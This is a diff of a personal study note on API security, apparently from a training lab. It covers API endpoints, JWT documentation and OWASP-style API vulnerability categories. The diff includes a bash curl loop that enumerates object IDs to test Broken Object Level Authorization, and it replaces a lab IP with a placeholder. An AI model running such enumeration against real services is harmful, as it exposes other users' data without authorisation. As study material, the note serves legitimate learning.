@@ -1,3 +1,8 @@
+---
+publish: true
+tags:
+  - security
+---
 # API 
 
 An **API endpoint** is a specific URL 
@@ -22,7 +27,7 @@ https://medium.com/@settawatjanpuk/beginner-%E0%B8%A1%E0%B8%B2%E0%B8%97%E0%B8%B3
 **documentation**: https://datatracker.ietf.org/doc/html/rfc7519
 `Broken Object Level Authorization` (BOLA)
 ```bash
-for ((i=1; i<= 20; i++)); do curl -s -w "\n" -X 'GET'   'http://94.237.50.202:31712/api/v1/suppliers/quarterly-reports/'$i''   -H 'accept: application/json'   -H 'Authorization: Bearer <TOKEN>' | jq; done
+for ((i=1; i<= 20; i++)); do curl -s -w "\n" -X 'GET'   'http://<target>/api/v1/suppliers/quarterly-reports/'$i''   -H 'accept: application/json'   -H 'Authorization: Bearer <TOKEN>' | jq; done
 ```
 **Improper Restriction of Excessive Authentication Attempts**
 **Broken Object Property Level Authorization**
